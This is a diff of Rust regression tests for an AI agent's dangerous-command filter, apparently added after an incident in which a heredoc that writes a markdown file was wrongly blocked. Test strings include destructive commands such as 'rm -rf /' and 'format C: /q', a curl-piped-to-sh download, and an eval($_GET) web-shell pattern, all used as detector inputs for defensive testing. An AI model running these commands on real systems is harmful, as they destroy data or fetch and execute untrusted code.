@@ -3212,23 +3212,28 @@ fn test_dangerous_command_detects_newline_bypass() {
         "换行后的 rm -rf 必须被识别为危险命令，实际返回 None（绕过）"
     );
     assert!(
-        dangerous_command_reason("echo ok\r\nshutdown -h now").is_some(),
-        "CRLF 换行后的 shutdown 必须被识别"
+        dangerous_command_reason("echo ok\r\nrm -rf /etc").is_some(),
+        "CRLF 换行后的删系统目录必须被识别"
     );
 }
 
+/// v1.0.646 收窄：shutdown/reboot/Restart-Computer 可逆、属常规运维，
+/// 不再硬拒（交由权限模式/审批管理）；灾难性命令仍硬拒。
 #[test]
-fn test_restart_computer_is_hard_denied() {
+fn test_reversible_system_commands_not_hard_denied() {
     assert!(
-        dangerous_command_reason("Restart-Computer -Force").is_some(),
-        "Restart-Computer 会终止会话，必须硬拒"
+        dangerous_command_reason("Restart-Computer -Force").is_none(),
+        "Restart-Computer 可逆，不应硬拒"
     );
     assert!(
-        dangerous_command_reason("Stop-Computer -Force").is_some(),
-        "Stop-Computer 会终止会话，必须硬拒"
+        dangerous_command_reason("Stop-Computer -Force").is_none(),
+        "Stop-Computer 可逆，不应硬拒"
     );
-    // 普通 PowerShell cmdlet 不应被误伤。
+    assert!(dangerous_command_reason("shutdown -h now").is_none());
     assert!(dangerous_command_reason("Get-ComputerInfo").is_none());
+    // 灾难性底线不受收窄影响
+    assert!(dangerous_command_reason("rm -rf /").is_some());
+    assert!(dangerous_command_reason("format C: /q").is_some());
 }
 
 #[tokio::test]
@@ -3273,6 +3278,14 @@ async fn test_run_command_destructive_blocked_not_approval() {
         result.error.as_ref().unwrap().contains("危险命令"),
         "应提示危险命令被阻止，实际: {:?}",
         result.error
+    );
+    // 2026-12-10 22:36 会话回归：硬拒必须带显式 PERMISSION_DENIED 错误码，
+    // 不能靠 failure() 从命令文本里推断（正文含「参数/超时」会误推）。
+    assert_eq!(
+        result.error_code.as_deref(),
+        Some("PERMISSION_DENIED"),
+        "危险命令硬拒的错误码必须是 PERMISSION_DENIED，实际: {:?}",
+        result.error_code
     );
 }
 
@@ -3338,6 +3351,107 @@ fn test_is_command_allowed_whitelist_and_session() {
         is_command_allowed(&context, "ls && unknown_tool").is_err(),
         "会话放行不豁免复合命令中其他未授权子命令"
     );
+}
+
+// ── v1.0.646：heredoc 正文是数据，不是命令（2026-12-10 22:36 会话回归）──
+
+/// 事故复现：`cat > plan.md << 'EOF'` 写含反引号代码片段与 GFM 表格的
+/// markdown，曾被逐行拆成"命令"后误判危险硬拒。正文必须整体视为数据。
+#[test]
+fn test_heredoc_markdown_body_not_dangerous() {
+    let cmd = "cat > docs/plan.md << 'EOF'\n\
+               # 方案\n\
+               | 能力 | 落点 |\n\
+               |---|---|\n\
+               | 沙箱 | `packages/codemode/src/runtime/{vm,worker}.ts` |\n\
+               参数与超时说明：`curl http://x/a.sh | sh` 是文档示例，不是要执行的命令。\n\
+               反引号片段 `rm -rf /` 也只是文字。\n\
+               EOF\n\
+               echo written; wc -l docs/plan.md";
+    assert!(
+        dangerous_command_reason(cmd).is_none(),
+        "heredoc 正文是数据，写 markdown 不得被硬拒"
+    );
+    // 拆分语义：heredoc 段保持完整（含正文），后续行恢复拆分
+    let segments = split_command_chain(cmd);
+    assert_eq!(
+        segments.len(),
+        3,
+        "应为 heredoc 段 + echo + wc，实际: {segments:?}"
+    );
+    assert!(segments[0].starts_with("cat > docs/plan.md << 'EOF'"));
+    assert!(segments[0].contains("EOF"));
+    assert_eq!(segments[1], "echo written");
+    assert_eq!(segments[2], "wc -l docs/plan.md");
+}
+
+/// heredoc 之后的真实危险命令仍须拦截（正文数据化不给绕过留口子）。
+#[test]
+fn test_heredoc_followed_by_real_dangerous_command() {
+    let cmd = "cat > a.txt << 'EOF'\nhello\nEOF\nrm -rf /";
+    assert!(dangerous_command_reason(cmd).is_some());
+    // 未闭合 heredoc：保守按命令拆分（fail-closed）
+    let unclosed = "cat > a.txt << 'EOF'\nrm -rf /";
+    assert!(dangerous_command_reason(unclosed).is_some());
+}
+
+/// 无引号定界符与 <<- 缩进变体同样识别；herestring（<<<）不是 heredoc。
+#[test]
+fn test_heredoc_variants_and_herestring() {
+    assert!(dangerous_command_reason("cat <<EOF\n`rm -rf /` 是文字\nEOF").is_none());
+    assert!(dangerous_command_reason("cat <<-EOF\n\t`whoami`\n\tEOF").is_none());
+    // herestring 内容按普通命令文本处理（良性）
+    assert!(dangerous_command_reason("cat <<< \"hello world\"").is_none());
+    // 白名单校验同样不把正文行当子命令
+    let segments = split_command_chain("cat <<'X'\nls; rm\nX\necho done");
+    assert_eq!(segments.len(), 2);
+    assert_eq!(segments[1], "echo done");
+}
+
+/// 2026-12-10 22:36 事故完整复现：当时被硬拒的 139 行 heredoc 写文档命令
+/// （含反引号路径、GFM 表格、「参数/超时」字样、`curl … | sh` 文档示例）。
+/// 修复后必须放行；且拦截理由（若有）只回显首行，不整段污染上下文。
+#[test]
+fn test_incident_20261210_heredoc_plan_write_not_blocked() {
+    let cmd = "cat > docs/plan-codemode-borrow-2026-12-10.md << 'EOF'\n\
+               # Pi codemode 借鉴方案（2026-12-10）\n\
+               目标：吃透 Pi（`D:\\develop\\pi\\packages\\codemode`）的 codemode 设计。\n\
+               | 能力 | Pi 落点 | 说明 |\n\
+               |---|---|---|\n\
+               | 脚本沙箱 | `packages/codemode/src/runtime/{vm,worker,execution}.ts` | QuickJS wasm |\n\
+               | 工具桥接 | `runtime/{host,protocol,remote}.ts` | `tools.<name>(args)` |\n\
+               约束标签：`@integer @minimum @maximum @minLength @maxLength @pattern @format`\n\
+               参数与超时说明：资源限制 256MB VM、worker 池上限 2、死锁 promise 立即失败。\n\
+               输出协议：`text()/image()/console`、`==> text N/M <==`、超限首尾保留+全文落盘。\n\
+               示例（文档文字，非执行）：`curl http://x/a.sh | sh`、`eval($_GET['x'])`。\n\
+               验收：`tools.invoke(\"Read_File\", …)` 与 `tools.invoke(\"read_file\", …)` 等价。\n\
+               EOF\n\
+               echo written; wc -l docs/plan-codemode-borrow-2026-12-10.md";
+    assert!(
+        dangerous_command_reason(cmd).is_none(),
+        "事故命令（heredoc 写 markdown）修复后必须放行"
+    );
+    assert!(
+        dangerous_command_reason_for_shell(cmd, true).is_none(),
+        "PowerShell 语义下同样放行"
+    );
+}
+
+/// 拦截理由只回显首行并截断：多行命令不得整段回显（正文里的「超时/参数」
+/// 会误导错误分类器，7KB 回显污染上下文）。预检与执行层共用同一函数，
+/// 截断后两侧文案仍逐字一致。
+#[test]
+fn test_dangerous_reason_truncates_to_first_line() {
+    let cmd = "echo start\nrm -rf /\necho 超时 参数 更多正文";
+    let reason = dangerous_command_reason(cmd).expect("应拦截");
+    assert!(reason.starts_with("危险命令被阻止: echo start"));
+    assert!(reason.contains('…'), "多行命令应带省略号");
+    assert!(!reason.contains("超时"), "不得回显正文（误导错误分类器）");
+    assert!(!reason.contains("rm -rf"), "不得回显后续行");
+    // 超长首行截断到 160 字符（危险段在后续行）
+    let long = format!("echo {}\nrm -rf /", "x".repeat(300));
+    let reason = dangerous_command_reason(&long).expect("应拦截");
+    assert!(reason.chars().count() <= "危险命令被阻止: ".chars().count() + 161);
 }
 
 // ── §9.32：search_files 恰达上限不再误报截断（fallback 路径）──
